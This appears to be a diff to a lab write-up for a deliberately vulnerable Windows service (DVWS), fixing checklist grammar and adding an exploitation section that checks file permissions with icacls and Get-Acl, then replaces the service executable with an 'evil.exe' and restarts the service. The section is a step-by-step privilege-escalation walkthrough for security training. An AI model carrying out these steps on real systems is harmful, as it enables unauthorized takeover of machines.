@@ -31,8 +31,8 @@ UserCanRestart : True
 According to the output of the script:  
 
 ☑️ the configuration of the `DVWS` service can be modified by the current user;  
-☑️ the `DVWS` service can started by the current user;  
-☑️ the `DVWS` service can restarted (i.e. it can be started and stopped) by the current user.
+☑️ the `DVWS` service can be started by the current user;  
+☑️ the `DVWS` service can be restarted (i.e. it can be started and stopped) by the current user.
 
 Exploit steps:
 
@@ -139,8 +139,8 @@ UserCanRestart    : True
 According to the output of the script:
 
 ☑️ the configuration of the `DVWS` service can be modified by the current user directly in the registry;  
-☑️ the `DVWS` service can started by the current user;  
-☑️ the `DVWS` service can restarted (i.e. it can be started and stopped) by the current user.  
+☑️ the `DVWS` service can be started by the current user;  
+☑️ the `DVWS` service can be restarted (i.e. it can be started and stopped) by the current user.  
 
 __Scenario #1__ - The current user has `WriteData/AddFile` rights
 
@@ -256,7 +256,84 @@ UserCanRestart    : True
 
 ### Exploitation
 
-:construction: TODO :construction:
+According to the output of the script:
+
+☑️ the executable used by the DVWS service can be modified by the current user;  
+☑️ the DVWS service can be started by the current user;  
+☑️ the DVWS service can be restarted (i.e. it can be started and stopped) by the current user.  
+
+Manual verification:
+
+* From a command prompt
+
+```console
+C:\Temp>icacls "C:\DVWS\Vuln Service\service.exe"
+C:\DVWS\Vuln Service\service.exe BUILTIN\Administrators:(I)(F)
+                                 NT AUTHORITY\SYSTEM:(I)(F)
+                                 BUILTIN\Users:(I)(RX)
+                                 NT AUTHORITY\Authenticated Users:(I)(M)
+
+Successfully processed 1 files; Failed processing 0 files
+```
+
+* With PowerShell
+
+```console
+PS C:\Temp> (Get-Acl "C:\DVWS\Vuln Service\service.exe").AccessToString
+BUILTIN\Administrators Allow  FullControl
+NT AUTHORITY\SYSTEM Allow  FullControl
+BUILTIN\Users Allow  ReadAndExecute, Synchronize
+NT AUTHORITY\Authenticated Users Allow  Modify, Synchronize
+```
+
+Exploit steps:
+
+1. Copy a malicious executable to the machine (e.g.: C:\Temp\evil.exe)
+2. Create a backup of the existing executable
+3. Stop the service
+4. Replace the content of the existing executable
+5. Start and Stop the service
+6. Cleanup
+
+⚠️ If the vulnerable service is started and you cannot stop it, you will not be able to overwrite the target executable because, as long as a process uses this binary, a `HANDLE` will remain open on the file. However, the service might still be exploitable, depending on the permissions of the folder.
+
+Create a backup of the existing executable
+```console
+C:\Temp>copy "C:\DVWS\Vuln Service\service.exe" .
+        1 file(s) copied.
+```
+
+Stop the service
+```console
+C:\Temp>net stop DVWS
+The Damn Vulnerable Windows Service service is stopping..
+The Damn Vulnerable Windows Service service was stopped successfully.
+```
+
+Replace the content of the existing executable
+```console
+C:\Temp>copy /Y evil.exe "C:\DVWS\Vuln Service\service.exe"
+        1 file(s) copied.
+```
+
+ℹ️ You can just `copy` your file and overwrite the existing one (`/Y` suppresses the confirmation prompt). The original permissions of the file will be preserved. In PowerShell, you can use `Copy-Item evil.exe "C:\DVWS\Vuln Service\service.exe" -Force`.
+
+```console
+C:\Temp>net start DVWS
+The service is not responding to the control function.
+
+More help is available by typing NET HELPMSG 2186.
+```
+
+Cleanup
+```console
+C:\Temp>copy /Y service.exe "C:\DVWS\Vuln Service\service.exe"
+        1 file(s) copied.
+
+C:\Temp>net start DVWS
+The Damn Vulnerable Windows Service service is starting.
+The Damn Vulnerable Windows Service service was started successfully.
+```
 
 ### Remediation
 
